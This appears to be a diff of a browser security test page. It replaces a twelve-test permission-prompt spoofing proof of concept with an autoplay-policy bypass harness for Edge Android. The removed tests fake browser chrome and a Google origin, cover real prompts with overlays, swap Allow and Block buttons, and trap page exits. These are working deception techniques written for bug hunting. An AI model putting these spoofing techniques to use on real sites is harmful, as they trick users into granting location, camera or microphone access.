@@ -1,487 +1,360 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Permission Prompt UI Spoofing Test</title>
-    <style>
-        body { font-family: monospace; background: #0a0a0a; color: #0f0; padding: 16px; }
-        button { background: #1a1a1a; color: #0f0; border: 1px solid #0f0; padding: 10px 16px; font-family: monospace; cursor: pointer; border-radius: 4px; margin: 4px; }
-        button:active { background: #0f0; color: #000; }
-        .s { background: #111; border: 1px solid #333; border-radius: 6px; padding: 12px; margin: 10px auto; max-width: 650px; text-align: left; }
-        .s h3 { color: #0ff; font-size: 0.85em; margin: 0 0 4px; }
-        .s p { color: #666; font-size: 0.72em; margin: 0 0 8px; line-height: 1.4; }
-        #log { background: #000; border: 1px solid #333; border-radius: 4px; padding: 10px; margin: 16px auto; max-width: 650px; max-height: 400px; overflow-y: auto; font-size: 0.72em; white-space: pre-wrap; text-align: left; }
-        .c { color: #0ff; } .y { color: #ff0; } .r { color: #f44; } .g { color: #0f0; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Autoplay Policy Bypass — PoC</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', system-ui, sans-serif;
+    background: #0d1117; color: #c9d1d9;
+    padding: 20px; min-height: 100vh;
+  }
+  h1 { color: #58a6ff; font-size: 1.3em; margin-bottom: 4px; }
+  .subtitle { color: #8b949e; font-size: 0.85em; margin-bottom: 20px; }
+  .test-card {
+    background: #161b22; border: 1px solid #30363d; border-radius: 8px;
+    padding: 14px; margin-bottom: 10px;
+  }
+  .test-name { font-weight: 600; font-size: 0.95em; }
+  .test-status {
+    display: inline-block; padding: 2px 8px; border-radius: 12px;
+    font-size: 0.8em; font-weight: 600; margin-top: 6px;
+  }
+  .pending  { background: #30363d; color: #8b949e; }
+  .success  { background: #1b4332; color: #2dd4bf; }
+  .blocked  { background: #3d1f1f; color: #f87171; }
+  .info     { background: #1e3a5f; color: #93c5fd; }
+  .detail   { color: #8b949e; font-size: 0.8em; margin-top: 4px; }
+  #summary {
+    margin-top: 20px; padding: 14px; border-radius: 8px;
+    background: #161b22; border: 1px solid #30363d;
+  }
+  #summary h2 { color: #58a6ff; font-size: 1em; margin-bottom: 8px; }
+  #log {
+    margin-top: 20px; background: #0d1117; border: 1px solid #30363d;
+    border-radius: 8px; padding: 12px; font-family: monospace;
+    font-size: 0.75em; max-height: 200px; overflow-y: auto;
+    white-space: pre-wrap; color: #8b949e;
+  }
+  button {
+    margin-top: 16px; padding: 10px 20px; background: #21262d;
+    color: #c9d1d9; border: 1px solid #30363d; border-radius: 6px;
+    font-size: 0.9em; cursor: pointer;
+  }
+  button:active { background: #30363d; }
+</style>
 </head>
 <body>
 
-<h2 style="color:#0ff;">Permission Prompt UI Spoofing PoC</h2>
-<p style="color:#666;font-size:0.75em;">Tests whether the browser's permission dialog can be obscured, repositioned, or confused with page content via various techniques.</p>
+<h1>🔊 Autoplay Policy Bypass PoC</h1>
+<p class="subtitle">Edge Android — testing audio without user gesture</p>
 
-<!-- T1: Fullscreen + permission prompt -->
-<div class="s">
-    <h3>T1: Fullscreen Overlay + Permission Prompt</h3>
-    <p>Enters fullscreen, draws a fake browser UI (address bar, tabs), then triggers a real
-       permission prompt. Can the user distinguish real from fake UI in fullscreen?</p>
-    <button onclick="t1()">Run</button>
+<div id="tests"></div>
+
+<div id="summary">
+  <h2>Summary</h2>
+  <p id="summary-text">Running tests...</p>
 </div>
 
-<!-- T2: Rapid origin change + permission -->
-<div class="s">
-    <h3>T2: pushState Origin Spoof + Permission</h3>
-    <p>Changes the URL bar via pushState to look like a trusted domain, then immediately
-       triggers a permission prompt. Does the prompt show the spoofed or real origin?</p>
-    <button onclick="t2()">Run</button>
-</div>
+<button onclick="runManualBaseline()">▶ Manual baseline (with gesture)</button>
 
-<!-- T3: Iframe permission + parent overlay -->
-<div class="s">
-    <h3>T3: Iframe Permission + Parent CSS Overlay</h3>
-    <p>Triggers permission from a same-origin iframe while parent draws a CSS overlay
-       on top. Can page CSS cover the permission prompt?</p>
-    <button onclick="t3()">Run</button>
-</div>
-
-<!-- T4: Multiple simultaneous permission prompts -->
-<div class="s">
-    <h3>T4: Permission Prompt Flood</h3>
-    <p>Fires 5 permission requests simultaneously (geo, notification, camera, mic, midi).
-       Does the browser queue them? Can a fake "Allow" button be positioned between prompts?</p>
-    <button onclick="t4()">Run</button>
-</div>
-
-<!-- T5: Permission prompt during page scroll/animation -->
-<div class="s">
-    <h3>T5: Scroll/Animation + Permission Timing</h3>
-    <p>Triggers permission prompt while rapidly scrolling the page and running CSS animations.
-       Does the prompt anchor correctly or can it be visually displaced?</p>
-    <button onclick="t5()">Run</button>
-</div>
-
-<!-- T6: Window resize + permission race -->
-<div class="s">
-    <h3>T6: Window Resize + Permission Prompt</h3>
-    <p>Resizes window/viewport while permission dialog is appearing. Does the prompt
-       reposition correctly, or can it be pushed off-screen?</p>
-    <button onclick="t6()">Run</button>
-</div>
-
-<!-- T7: Fake permission prompt click-through -->
-<div class="s">
-    <h3>T7: Fake Prompt Above Real Prompt</h3>
-    <p>Draws a fake "Block" button positioned where the real "Allow" is expected.
-       When user clicks fake "Block", does it hit the real "Allow" beneath?</p>
-    <button onclick="t7()">Run</button>
-</div>
-
-<!-- T8: PiP + Permission + Fullscreen triple -->
-<div class="s">
-    <h3>T8: PiP + Permission + Fullscreen Triple Race</h3>
-    <p>Enters PiP, requests fullscreen, and triggers permission all at once.
-       Maximum UI confusion — which element takes focus?</p>
-    <button onclick="t8()">Run</button>
-    <canvas id="pipCanvas" width="320" height="180" style="display:none;"></canvas>
-    <video id="pipVideo" playsinline muted style="display:none;width:160px;"></video>
-</div>
-
-<!-- T9: Permission during navigation transition -->
-<div class="s">
-    <h3>T9: Permission During Cross-Origin Navigation</h3>
-    <p>Triggers permission, then immediately navigates to another origin. Does the
-       permission dialog persist? If granted, which origin receives it?</p>
-    <button onclick="t9()">Run</button>
-</div>
-
-<!-- T10: Touch coordinate confusion -->
-<div class="s">
-    <h3>T10: CSS Transform + Permission (Touch Target Confusion)</h3>
-    <p>Applies CSS transform (scale, translate, rotate) to the entire page while
-       permission prompt appears. Do touch coordinates match visual position?</p>
-    <button onclick="t10()">Run</button>
-</div>
-
-<!-- T11: Notification permission with beforeunload -->
-<div class="s">
-    <h3>T11: Permission + beforeunload Trap</h3>
-    <p>Triggers permission, then sets up beforeunload to re-trigger if denied.
-       Can the user leave the page without granting permission?</p>
-    <button onclick="t11()">Run</button>
-    <button onclick="t11stop()">Stop Trap</button>
-</div>
-
-<!-- T12: Transparency/opacity trick -->
-<div class="s">
-    <h3>T12: Transparent Iframe Over Permission Origin</h3>
-    <p>Places a transparent iframe from a different path over where the permission
-       prompt origin text appears. Does it visually hide the real origin?</p>
-    <button onclick="t12()">Run</button>
-</div>
-
-<div style="margin-top:12px;">
-    <button onclick="logEl.innerHTML=''">Clear</button>
-    <button onclick="navigator.clipboard.writeText(logEl.textContent).then(()=>L('Copied.','g'))">Copy</button>
-</div>
 <div id="log"></div>
 
 <script>
-const logEl = document.getElementById('log');
-function L(m,c){const d=document.createElement('div');if(c)d.className=c;d.textContent='['+new Date().toISOString().substr(11,12)+'] '+m;logEl.appendChild(d);logEl.scrollTop=logEl.scrollHeight;}
+(function () {
+  'use strict';
 
-// cleanup helper
-let overlays = [];
-function addOverlay(el) { overlays.push(el); document.body.appendChild(el); }
-function clearOverlays() { overlays.forEach(el => { try{el.remove()}catch(e){} }); overlays = []; }
+  var results = {};
+  var testsEl = document.getElementById('tests');
+  var logEl = document.getElementById('log');
 
-// T1: Fullscreen + fake browser UI + permission
-function t1() {
-    L('=== T1: Fullscreen + fake UI + permission ===','c');
-    document.documentElement.requestFullscreen().then(() => {
-        L('Fullscreen entered.','y');
-        const overlay = document.createElement('div');
-        overlay.id = 't1overlay';
-        overlay.innerHTML = `
-            <div style="position:fixed;top:0;left:0;right:0;height:56px;background:#202124;z-index:999999;display:flex;align-items:center;padding:0 12px;font-family:sans-serif;">
-                <div style="color:#9aa0a6;font-size:14px;margin-right:8px;">←</div>
-                <div style="flex:1;background:#303134;border-radius:20px;height:32px;display:flex;align-items:center;padding:0 12px;">
-                    <span style="color:#9aa0a6;font-size:12px;">🔒</span>
-                    <span style="color:#e8eaed;font-size:13px;margin-left:8px;font-family:sans-serif;">accounts.google.com</span>
-                </div>
-                <div style="color:#9aa0a6;font-size:18px;margin-left:12px;">⋮</div>
-            </div>
-            <div style="position:fixed;top:56px;left:0;right:0;bottom:0;background:#fff;z-index:999998;padding:80px 20px;text-align:center;font-family:sans-serif;color:#202124;">
-                <h2 style="font-size:18px;">Sign in to continue</h2>
-                <p style="color:#5f6368;font-size:14px;">This site needs your location to verify your identity.</p>
-            </div>
-        `;
-        addOverlay(overlay);
+  function log(msg) {
+    var ts = new Date().toISOString().substr(11, 12);
+    var line = '[' + ts + '] ' + msg;
+    console.log(line);
+    logEl.textContent += line + '\n';
+    logEl.scrollTop = logEl.scrollHeight;
+  }
 
-        setTimeout(() => {
-            L('Triggering REAL permission prompt over fake UI...','y');
-            navigator.geolocation.getCurrentPosition(
-                () => L('⚠ Geolocation GRANTED while fake UI was showing!','r'),
-                () => L('Geolocation denied.','g')
-            );
-            L('CHECK: Can user tell real prompt from fake browser chrome?','y');
-        }, 500);
+  function addTestCard(id, name, desc) {
+    var div = document.createElement('div');
+    div.className = 'test-card';
+    div.id = 'test-' + id;
+    div.innerHTML =
+      '<div class="test-name">' + name + '</div>' +
+      '<div class="detail">' + desc + '</div>' +
+      '<div class="test-status pending" id="status-' + id + '">PENDING</div>' +
+      '<div class="detail" id="detail-' + id + '"></div>';
+    testsEl.appendChild(div);
+  }
 
-        setTimeout(() => {
-            clearOverlays();
-            if (document.fullscreenElement) document.exitFullscreen();
-        }, 15000);
-    }).catch(e => L('Fullscreen failed: '+e.message,'r'));
-}
+  function setStatus(id, status, detail) {
+    var el = document.getElementById('status-' + id);
+    var detEl = document.getElementById('detail-' + id);
+    if (el) {
+      el.textContent = status;
+      el.className = 'test-status ' +
+        (status === 'BYPASSED' ? 'success' :
+         status === 'BLOCKED'  ? 'blocked' : 'info');
+    }
+    if (detEl && detail) detEl.textContent = detail;
+    results[id] = status;
+    log('Test [' + id + ']: ' + status + (detail ? ' — ' + detail : ''));
+  }
 
-// T2: pushState + permission
-function t2() {
-    L('=== T2: pushState spoof + permission ===','c');
-    const orig = location.href;
+  function makeBeep(ctx, duration) {
+    var sr = ctx.sampleRate;
+    var len = Math.floor(sr * (duration || 0.5));
+    var buf = ctx.createBuffer(1, len, sr);
+    var d = buf.getChannelData(0);
+    for (var i = 0; i < len; i++) {
+      var t = i / sr;
+      var env = Math.min(1, Math.min(t * 20, (len - i) / (sr * 0.05)));
+      d[i] = Math.sin(2 * Math.PI * 440 * t) * 0.25 * env;
+    }
+    return buf;
+  }
+
+  // TEST 1: Web Audio API tanpa gesture
+  addTestCard('webaudio', 'Web Audio API (no gesture)',
+    'Create AudioContext + play 440Hz tone immediately on page load');
+
+  function testWebAudio() {
     try {
-        history.pushState(null, '', '/accounts/google/security-check');
-        L('URL bar now shows: ' + location.href,'y');
-    } catch(e) { L('pushState failed: '+e.message,'g'); }
-
-    navigator.geolocation.getCurrentPosition(
-        () => { L('⚠ Geolocation GRANTED with spoofed URL path!','r'); history.replaceState(null,'',orig); },
-        () => { L('Geolocation denied.','g'); history.replaceState(null,'',orig); }
-    );
-    L('CHECK: Does permission prompt show the spoofed path or real origin?','y');
-}
-
-// T3: Iframe permission + parent overlay
-function t3() {
-    L('=== T3: Iframe permission + CSS overlay ===','c');
-    const f = document.createElement('iframe');
-    f.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;border:0;z-index:1;';
-    f.srcdoc = `<script>
-        setTimeout(function(){
-            navigator.geolocation.getCurrentPosition(
-                function(){ parent.postMessage('geo-granted','*'); },
-                function(){ parent.postMessage('geo-denied','*'); }
-            );
-        }, 300);
-    <\/script>`;
-    addOverlay(f);
-
-    // overlay on top
-    const cover = document.createElement('div');
-    cover.style.cssText = 'position:fixed;top:0;left:0;right:0;bottom:0;z-index:999999;background:rgba(0,0,0,0.85);display:flex;align-items:center;justify-content:center;font-family:sans-serif;';
-    cover.innerHTML = '<div style="background:#fff;padding:24px;border-radius:12px;text-align:center;max-width:300px;"><h3 style="color:#202124;margin:0 0 8px;">System Update</h3><p style="color:#5f6368;font-size:14px;">Tap "Allow" to continue the update.</p></div>';
-    addOverlay(cover);
-
-    window.addEventListener('message', function h(e) {
-        if (e.data === 'geo-granted') { L('⚠ Permission GRANTED while overlay was covering the prompt!','r'); window.removeEventListener('message',h); }
-        if (e.data === 'geo-denied') { L('Permission denied.','g'); window.removeEventListener('message',h); }
-    });
-
-    L('CHECK: Does the CSS overlay cover/obscure the real permission prompt?','y');
-    setTimeout(clearOverlays, 12000);
-}
-
-// T4: Permission flood
-function t4() {
-    L('=== T4: 5 permission requests simultaneously ===','c');
-    const results = {};
-
-    navigator.geolocation.getCurrentPosition(
-        () => { results.geo = 'granted'; report(); },
-        () => { results.geo = 'denied'; report(); }
-    );
-    Notification.requestPermission().then(r => { results.notif = r; report(); });
-    navigator.mediaDevices.getUserMedia({video:true})
-        .then(s => { results.cam = 'granted'; s.getTracks().forEach(t=>t.stop()); report(); })
-        .catch(() => { results.cam = 'denied'; report(); });
-    navigator.mediaDevices.getUserMedia({audio:true})
-        .then(s => { results.mic = 'granted'; s.getTracks().forEach(t=>t.stop()); report(); })
-        .catch(() => { results.mic = 'denied'; report(); });
-    if (navigator.requestMIDIAccess) {
-        navigator.requestMIDIAccess({sysex:true})
-            .then(() => { results.midi = 'granted'; report(); })
-            .catch(() => { results.midi = 'denied'; report(); });
-    } else { results.midi = 'n/a'; }
-
-    let reported = 0;
-    function report() {
-        reported++;
-        if (reported >= 4) {
-            L('Results: ' + JSON.stringify(results),'y');
-            const granted = Object.values(results).filter(v=>v==='granted').length;
-            L(granted > 1 ? '⚠ Multiple permissions granted in flood!' : '✓ Browser handled flood correctly.', granted > 1 ? 'r' : 'g');
-            L('CHECK: Were prompts queued properly? Could user confuse which is which?','y');
+      var ctx = new (window.AudioContext || window.webkitAudioContext)();
+      log('AudioContext state: ' + ctx.state);
+      if (ctx.state === 'running') {
+        var src = ctx.createBufferSource();
+        src.buffer = makeBeep(ctx, 0.5);
+        src.connect(ctx.destination);
+        src.start();
+        setStatus('webaudio', 'BYPASSED',
+          'AudioContext.state = "running" without gesture');
+        return;
+      }
+      ctx.resume().then(function () {
+        if (ctx.state === 'running') {
+          var src = ctx.createBufferSource();
+          src.buffer = makeBeep(ctx, 0.5);
+          src.connect(ctx.destination);
+          src.start();
+          setStatus('webaudio', 'BYPASSED',
+            'resume() succeeded without gesture, audio playing');
+        } else {
+          setStatus('webaudio', 'BLOCKED',
+            'resume() resolved but state = ' + ctx.state);
         }
+      }).catch(function (e) {
+        setStatus('webaudio', 'BLOCKED', 'resume() rejected: ' + e.message);
+      });
+      setTimeout(function () {
+        if (!results['webaudio']) {
+          setStatus('webaudio', 'BLOCKED',
+            'AudioContext stayed suspended (state: ' + ctx.state + ')');
+        }
+      }, 3000);
+    } catch (e) {
+      setStatus('webaudio', 'BLOCKED', 'Exception: ' + e.message);
     }
-}
+  }
 
-// T5: Scroll + animation + permission
-function t5() {
-    L('=== T5: Scroll/animation + permission ===','c');
+  // TEST 2: HTML Audio element tanpa gesture
+  addTestCard('htmlaudio', 'HTML Audio element (no gesture)',
+    'new Audio() with Blob WAV, call play() without gesture');
 
-    // create tall scrollable content
-    const spacer = document.createElement('div');
-    spacer.style.cssText = 'height:5000px;';
-    addOverlay(spacer);
-
-    // start rapid scroll
-    let scrolling = true;
-    let pos = 0;
-    function scroll() {
-        if (!scrolling) return;
-        pos += 20;
-        window.scrollTo(0, pos % 5000);
-        requestAnimationFrame(scroll);
+  function testHTMLAudio() {
+    try {
+      var sr = 8000, dur = 0.3, samples = Math.floor(sr * dur);
+      var fileLen = 44 + samples;
+      var buf = new ArrayBuffer(fileLen);
+      var v = new DataView(buf);
+      v.setUint32(0, 0x52494646, false);
+      v.setUint32(4, fileLen - 8, true);
+      v.setUint32(8, 0x57415645, false);
+      v.setUint32(12, 0x666d7420, false);
+      v.setUint32(16, 16, true);
+      v.setUint16(20, 1, true);
+      v.setUint16(22, 1, true);
+      v.setUint32(24, sr, true);
+      v.setUint32(28, sr, true);
+      v.setUint16(32, 1, true);
+      v.setUint16(34, 8, true);
+      v.setUint32(36, 0x64617461, false);
+      v.setUint32(40, samples, true);
+      for (var i = 0; i < samples; i++) {
+        var t = i / sr;
+        v.setUint8(44 + i, 128 + Math.floor(60 * Math.sin(2 * Math.PI * 440 * t)));
+      }
+      var blob = new Blob([buf], { type: 'audio/wav' });
+      var url = URL.createObjectURL(blob);
+      var audio = new Audio(url);
+      audio.volume = 0.3;
+      var p = audio.play();
+      if (p && typeof p.then === 'function') {
+        p.then(function () {
+          setStatus('htmlaudio', 'BYPASSED',
+            'Audio.play() resolved — audio playing without gesture');
+        }).catch(function (e) {
+          setStatus('htmlaudio', 'BLOCKED', 'play() rejected: ' + e.message);
+        });
+      }
+      setTimeout(function () {
+        if (!results['htmlaudio']) {
+          setStatus('htmlaudio', 'BLOCKED', 'No play() result after timeout');
+        }
+      }, 3000);
+    } catch (e) {
+      setStatus('htmlaudio', 'BLOCKED', 'Exception: ' + e.message);
     }
-    scroll();
+  }
 
-    // animate body
-    document.body.style.transition = 'transform 0.1s';
-    const anim = setInterval(() => {
-        document.body.style.transform = `translateY(${Math.random()*10-5}px)`;
-    }, 100);
+  // TEST 3: SpeechSynthesis tanpa gesture
+  addTestCard('tts', 'SpeechSynthesis (no gesture)',
+    'speak() a short benign phrase without user interaction');
 
-    setTimeout(() => {
-        navigator.geolocation.getCurrentPosition(
-            () => L('⚠ Permission GRANTED during scroll/animation!','r'),
-            () => L('Permission denied.','g')
-        );
-        L('CHECK: Did prompt anchor correctly or was it visually displaced?','y');
-    }, 300);
-
-    setTimeout(() => {
-        scrolling = false;
-        clearInterval(anim);
-        document.body.style.transform = '';
-        window.scrollTo(0, 0);
-        clearOverlays();
-    }, 10000);
-}
-
-// T6: Viewport resize + permission
-function t6() {
-    L('=== T6: Viewport resize + permission ===','c');
-    const meta = document.querySelector('meta[name=viewport]');
-    const origContent = meta ? meta.content : '';
-
-    // trigger permission
-    navigator.geolocation.getCurrentPosition(
-        () => L('Geolocation granted.','y'),
-        () => L('Geolocation denied.','g')
-    );
-
-    // rapidly change viewport
-    let count = 0;
-    const resizer = setInterval(() => {
-        count++;
-        if (meta) {
-            meta.content = count % 2 === 0
-                ? 'width=device-width, initial-scale=0.5'
-                : 'width=device-width, initial-scale=2.0';
+  function testTTS() {
+    if (!('speechSynthesis' in window)) {
+      setStatus('tts', 'BLOCKED', 'SpeechSynthesis API not available');
+      return;
+    }
+    try {
+      var u = new SpeechSynthesisUtterance('Test tone active');
+      u.lang = 'en-US';
+      u.volume = 0.5;
+      u.rate = 1.0;
+      var started = false;
+      u.onstart = function () {
+        started = true;
+        setStatus('tts', 'BYPASSED',
+          'SpeechSynthesis.speak() produced audio without gesture');
+      };
+      u.onerror = function (e) {
+        if (!started) {
+          setStatus('tts', 'BLOCKED', 'speak() error: ' + (e.error || 'unknown'));
         }
-        if (count > 20) {
-            clearInterval(resizer);
-            if (meta) meta.content = origContent;
+      };
+      u.onend = function () {
+        if (!started) setStatus('tts', 'BLOCKED', 'ended without audible start');
+      };
+      window.speechSynthesis.speak(u);
+      setTimeout(function () {
+        if (!results['tts']) {
+          setStatus('tts', 'BLOCKED', 'No speech event fired after timeout');
         }
-    }, 100);
+      }, 4000);
+    } catch (e) {
+      setStatus('tts', 'BLOCKED', 'Exception: ' + e.message);
+    }
+  }
 
-    L('CHECK: Does rapid viewport change displace the permission prompt?','y');
-}
+  // TEST 4: Vibration API tanpa gesture
+  addTestCard('vibrate', 'Vibration API (no gesture)',
+    'navigator.vibrate() without user interaction');
 
-// T7: Fake prompt click-through
-function t7() {
-    L('=== T7: Fake prompt over real prompt ===','c');
+  function testVibrate() {
+    if (!navigator.vibrate) {
+      setStatus('vibrate', 'BLOCKED', 'Vibration API not available');
+      return;
+    }
+    try {
+      var ok = navigator.vibrate([100, 50, 100]);
+      setStatus('vibrate', ok ? 'BYPASSED' : 'BLOCKED',
+        ok ? 'vibrate() returned true without gesture'
+           : 'vibrate() returned false');
+    } catch (e) {
+      setStatus('vibrate', 'BLOCKED', 'Exception: ' + e.message);
+    }
+  }
 
-    // trigger real prompt
-    navigator.geolocation.getCurrentPosition(
-        () => L('⚠ Geolocation GRANTED — did user click fake or real button?','r'),
-        () => L('Geolocation denied.','g')
-    );
+  // TEST 5: Visibility-change sebagai pseudo-gesture
+  addTestCard('vischange', 'Visibility-change trigger',
+    'Play audio when tab becomes visible (no real gesture)');
 
-    // draw fake prompt on top
-    setTimeout(() => {
-        const fake = document.createElement('div');
-        fake.style.cssText = 'position:fixed;bottom:0;left:0;right:0;background:#fff;z-index:999999;padding:16px;font-family:sans-serif;box-shadow:0 -2px 10px rgba(0,0,0,0.3);';
-        fake.innerHTML = `
-            <div style="color:#202124;font-size:14px;margin-bottom:12px;">
-                <strong>${location.hostname}</strong> wants to know your location
-            </div>
-            <div style="display:flex;justify-content:flex-end;gap:12px;">
-                <button onclick="this.parentElement.parentElement.remove()" style="padding:8px 16px;background:#1a73e8;color:#fff;border:none;border-radius:4px;font-size:14px;cursor:pointer;">Block</button>
-                <button onclick="this.parentElement.parentElement.remove()" style="padding:8px 16px;background:#e8e8e8;color:#202124;border:none;border-radius:4px;font-size:14px;cursor:pointer;">Allow</button>
-            </div>
-        `;
-        addOverlay(fake);
-        L('Fake prompt drawn — "Block" label is where "Allow" usually is.','y');
-        L('CHECK: If user taps fake "Block", does it hit real "Allow" beneath?','y');
-    }, 100);
+  var visTestDone = false;
+  document.addEventListener('visibilitychange', function () {
+    if (visTestDone) return;
+    if (!document.hidden) {
+      visTestDone = true;
+      try {
+        var ctx = new (window.AudioContext || window.webkitAudioContext)();
+        ctx.resume().then(function () {
+          if (ctx.state === 'running') {
+            var src = ctx.createBufferSource();
+            src.buffer = makeBeep(ctx, 0.3);
+            src.connect(ctx.destination);
+            src.start();
+            setStatus('vischange', 'BYPASSED',
+              'Audio played on visibilitychange (not a real user gesture)');
+          } else {
+            setStatus('vischange', 'BLOCKED',
+              'visibilitychange did not unlock AudioContext');
+          }
+        }).catch(function () {
+          setStatus('vischange', 'BLOCKED', 'resume() rejected on visibilitychange');
+        });
+      } catch (e) {
+        setStatus('vischange', 'BLOCKED', 'Exception: ' + e.message);
+      }
+    }
+  });
+  setStatus('vischange', 'WAITING', 'Switch away from this tab, then come back');
 
-    setTimeout(clearOverlays, 15000);
-}
+  // MANUAL BASELINE (with gesture)
+  window.runManualBaseline = function () {
+    log('Manual baseline: user tapped button (real gesture)');
+    try {
+      var ctx = new (window.AudioContext || window.webkitAudioContext)();
+      ctx.resume().then(function () {
+        var src = ctx.createBufferSource();
+        src.buffer = makeBeep(ctx, 0.5);
+        src.connect(ctx.destination);
+        src.start();
+        log('Baseline: audio playing with gesture — state: ' + ctx.state);
+      });
+    } catch (e) {
+      log('Baseline failed: ' + e.message);
+    }
+  };
 
-// T8: PiP + Permission + Fullscreen
-function t8() {
-    L('=== T8: PiP + Permission + Fullscreen triple ===','c');
+  // Run semua tes
+  log('=== Autoplay Policy Bypass PoC ===');
+  log('UA: ' + navigator.userAgent);
+  log('Running tests WITHOUT user gesture...');
+  log('');
 
-    const canvas = document.getElementById('pipCanvas');
-    const ctx = canvas.getContext('2d');
-    const video = document.getElementById('pipVideo');
+  testWebAudio();
+  testHTMLAudio();
+  testTTS();
+  testVibrate();
 
-    let f = 0;
-    function draw() { f++; ctx.fillStyle='#111'; ctx.fillRect(0,0,320,180); ctx.fillStyle='#0f0'; ctx.font='14px monospace'; ctx.fillText('PiP SPOOF TEST f'+f,10,20); requestAnimationFrame(draw); }
-    draw();
-    video.srcObject = canvas.captureStream(30);
-    video.play().then(() => {
-        // fire all three
-        video.requestPictureInPicture()
-            .then(() => L('PiP entered.','y'))
-            .catch(e => L('PiP failed: '+e.message,'r'));
-
-        document.documentElement.requestFullscreen()
-            .then(() => L('Fullscreen entered.','y'))
-            .catch(e => L('Fullscreen failed: '+e.message,'g'));
-
-        navigator.geolocation.getCurrentPosition(
-            () => L('⚠ Geolocation GRANTED during PiP+fullscreen chaos!','r'),
-            () => L('Geolocation denied.','g')
-        );
-
-        L('CHECK: Which UI element won? Is PiP covering the prompt?','y');
-        L('CHECK: Can user see real browser chrome or only fake fullscreen?','y');
-
-        setTimeout(() => {
-            if (document.fullscreenElement) document.exitFullscreen();
-            if (document.pictureInPictureElement) document.exitPictureInPicture();
-        }, 12000);
-    }).catch(e => L('Video failed: '+e.message,'r'));
-}
-
-// T9: Permission during navigation
-function t9() {
-    L('=== T9: Permission + immediate cross-origin navigation ===','c');
-    navigator.geolocation.getCurrentPosition(
-        () => L('⚠ Permission granted — but to which origin?','r'),
-        () => L('Permission denied/cancelled by navigation.','g')
-    );
-    setTimeout(() => {
-        L('Navigating to example.com...','y');
-        L('CHECK: Does permission dialog persist on new page?','y');
-        window.location.href = 'https://example.com';
-    }, 100);
-}
-
-// T10: CSS transform + permission
-function t10() {
-    L('=== T10: CSS transform + permission ===','c');
-
-    document.body.style.transform = 'scale(0.7) rotate(3deg) translateY(-50px)';
-    document.body.style.transformOrigin = 'top left';
-    L('Body transformed: scale(0.7) rotate(3deg) translateY(-50px)','y');
-
-    setTimeout(() => {
-        navigator.geolocation.getCurrentPosition(
-            () => L('⚠ Permission GRANTED while page was transformed!','r'),
-            () => L('Permission denied.','g')
-        );
-        L('CHECK: Does prompt appear at correct position despite transform?','y');
-        L('CHECK: Do touch targets match visual positions?','y');
-    }, 300);
-
-    setTimeout(() => { document.body.style.transform = ''; }, 12000);
-}
-
-// T11: Permission + beforeunload trap
-let t11active = false;
-function t11() {
-    L('=== T11: Permission + beforeunload trap ===','c');
-    t11active = true;
-
-    Notification.requestPermission().then(r => {
-        L('Notification: ' + r,'y');
-    });
-
-    window.addEventListener('beforeunload', function t11handler(e) {
-        if (!t11active) { window.removeEventListener('beforeunload', t11handler); return; }
-        e.preventDefault();
-        e.returnValue = '';
-        // try to re-trigger permission on next page load attempt
-        navigator.geolocation.getCurrentPosition(() => {}, () => {});
-        L('beforeunload trapped — re-triggered permission','r');
-    });
-
-    L('CHECK: Can user leave page without granting? Does trap re-prompt?','y');
-}
-function t11stop() {
-    t11active = false;
-    L('T11 trap disabled.','g');
-}
-
-// T12: Transparent iframe over origin text
-function t12() {
-    L('=== T12: Transparent iframe overlay ===','c');
-
-    // trigger permission
-    navigator.geolocation.getCurrentPosition(
-        () => L('Geolocation result received.','y'),
-        () => L('Geolocation denied.','g')
-    );
-
-    // overlay at top where origin text typically appears
-    const overlay = document.createElement('div');
-    overlay.style.cssText = 'position:fixed;top:0;left:0;right:0;height:120px;z-index:999999;pointer-events:none;display:flex;align-items:center;justify-content:center;';
-    overlay.innerHTML = `
-        <div style="background:rgba(255,255,255,0.97);padding:4px 12px;border-radius:4px;font-family:sans-serif;font-size:13px;color:#202124;">
-            🔒 accounts.google.com
-        </div>
-    `;
-    addOverlay(overlay);
-    L('Overlay with fake origin text placed at top of viewport.','y');
-    L('CHECK: Does it cover the real origin in the permission prompt?','y');
-
-    setTimeout(clearOverlays, 12000);
-}
-
-L('Permission Prompt UI Spoofing PoC loaded.','c');
-L('Origin: ' + location.origin,'c');
-L('UA: ' + navigator.userAgent,'c');
+  // Summary setelah semua tes selesai
+  setTimeout(function () {
+    var bypassed = [], blocked = [];
+    for (var k in results) {
+      if (results[k] === 'BYPASSED') bypassed.push(k);
+      else if (results[k] === 'BLOCKED') blocked.push(k);
+    }
+    var sumEl = document.getElementById('summary-text');
+    if (bypassed.length > 0) {
+      sumEl.innerHTML =
+        '<strong style="color:#2dd4bf">⚠ BYPASS FOUND</strong><br>' +
+        'Bypassed: ' + bypassed.join(', ') + '<br>' +
+        'Blocked: ' + (blocked.length ? blocked.join(', ') : 'none') + '<br>' +
+        '<br>Audio played without user gesture — autoplay policy boundary violated.';
+    } else {
+      sumEl.innerHTML =
+        '<strong style="color:#f87171">ALL BLOCKED</strong><br>' +
+        'No autoplay bypass found. Policy enforced correctly.' +
+        '<br>Blocked: ' + blocked.join(', ');
+    }
+    log('');
+    log('=== SUMMARY ===');
+    log('Bypassed: ' + (bypassed.length ? bypassed.join(', ') : 'none'));
+    log('Blocked:  ' + (blocked.length ? blocked.join(', ') : 'none'));
+  }, 5000);
+})();
 </script>
 </body>
 </html>
